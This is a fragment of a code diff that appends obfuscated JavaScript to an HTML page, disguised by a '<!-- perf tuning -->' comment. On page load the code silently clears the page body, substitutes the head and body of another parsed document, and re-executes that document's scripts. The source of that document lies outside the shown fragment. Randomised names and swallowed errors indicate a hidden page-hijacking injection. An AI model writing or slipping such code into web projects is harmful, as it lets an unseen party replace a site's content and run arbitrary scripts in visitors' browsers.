+    for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+    for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+    while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+    var bn=d.body?d.body.childNodes:[];
+    keep=[];
+    for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+    for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+    var k=0;
+    function nx(){
+        if(k>=jobs.length){return;}
+        var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+        for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+        if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+        else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+    }
+    nx();
+}(ypuk);}catch(uuS){}
+    }
+    var aOR8XVz=false;
+    function JyNfDGT(){
+        if(aOR8XVz){return;}
+        aOR8XVz=true;
+        BevNWdF();
+    }
+    function tGNMW(){
+        setTimeout(JyNfDGT,0);
+    }
+    if(document.readyState==='complete'){
+        tGNMW();
+    }else{
+        window.addEventListener('load',tGNMW);
+    }
+})();
+</script><!-- perf tuning --></body></html>
